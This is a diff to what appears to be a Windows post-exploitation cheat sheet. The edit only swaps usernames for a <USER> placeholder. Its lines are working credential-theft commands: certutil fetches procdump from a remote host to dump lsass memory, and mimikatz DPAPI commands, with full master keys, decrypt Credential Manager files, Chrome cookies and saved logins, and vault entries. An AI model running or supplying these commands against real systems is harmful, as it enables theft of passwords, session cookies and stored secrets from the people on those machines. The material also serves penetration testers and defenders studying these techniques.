@@ -150,8 +150,8 @@ Dump the lsass process with `procdump`
 
 ```powershell
 # HTTP method - using the default way
-certutil -urlcache -split -f http://live.sysinternals.com/procdump.exe C:\Users\Public\procdump.exe
-C:\Users\Public\procdump.exe -accepteula -ma lsass.exe lsass.dmp
+certutil -urlcache -split -f http://live.sysinternals.com/procdump.exe C:\Users\<USER>\procdump.exe
+C:\Users\<USER>\procdump.exe -accepteula -ma lsass.exe lsass.dmp
 
 # SMB method - using the pid
 net use Z: https://live.sysinternals.com
@@ -263,16 +263,16 @@ ts::logonpasswords
 
 ```powershell
 # check the folder to find credentials
-dir C:\Users\<username>\AppData\Local\Microsoft\Credentials\*
+dir C:\Users\<USER>\AppData\Local\Microsoft\Credentials\*
 
 # check the file with mimikatz
-$ mimikatz dpapi::cred /in:C:\Users\<username>\AppData\Local\Microsoft\Credentials\2647629F5AA74CD934ECD2F88D64ECD0
+$ mimikatz dpapi::cred /in:C:\Users\<USER>\AppData\Local\Microsoft\Credentials\2647629F5AA74CD934ECD2F88D64ECD0
 
 # find master key
 $ mimikatz !sekurlsa::dpapi
 
 # use master key
-$ mimikatz dpapi::cred /in:C:\Users\<username>\AppData\Local\Microsoft\Credentials\2647629F5AA74CD934ECD2F88D64ECD0 /masterkey:95664450d90eb2ce9a8b1933f823b90510b61374180ed5063043273940f50e728fe7871169c87a0bba5e0c470d91d21016311727bce2eff9c97445d444b6a17b
+$ mimikatz dpapi::cred /in:C:\Users\<USER>\AppData\Local\Microsoft\Credentials\2647629F5AA74CD934ECD2F88D64ECD0 /masterkey:95664450d90eb2ce9a8b1933f823b90510b61374180ed5063043273940f50e728fe7871169c87a0bba5e0c470d91d21016311727bce2eff9c97445d444b6a17b
 ```
 
 ### Chrome Cookies & Credential
@@ -280,7 +280,7 @@ $ mimikatz dpapi::cred /in:C:\Users\<username>\AppData\Local\Microsoft\Credentia
 ```powershell
 # Saved Cookies
 dpapi::chrome /in:"%localappdata%\Google\Chrome\User Data\Default\Cookies" /unprotect
-dpapi::chrome /in:"C:\Users\kbell\AppData\Local\Google\Chrome\User Data\Default\Cookies" /masterkey:9a6f199e3d2e698ce78fdeeefadc85c527c43b4e3c5518c54e95718842829b12912567ca0713c4bd0cf74743c81c1d32bbf10020c9d72d58c99e731814e4155b
+dpapi::chrome /in:"C:\Users\<USER>\AppData\Local\Google\Chrome\User Data\Default\Cookies" /masterkey:9a6f199e3d2e698ce78fdeeefadc85c527c43b4e3c5518c54e95718842829b12912567ca0713c4bd0cf74743c81c1d32bbf10020c9d72d58c99e731814e4155b
 
 # Saved Credential in Chrome
 dpapi::chrome /in:"%localappdata%\Google\Chrome\User Data\Default\Login Data" /unprotect
@@ -303,7 +303,7 @@ Attributes : 0
 ### Vault
 
 ```powershell
-vault::cred /in:C:\Users\demo\AppData\Local\Microsoft\Vault\"
+vault::cred /in:C:\Users\<USER>\AppData\Local\Microsoft\Vault\"
 ```
 
 
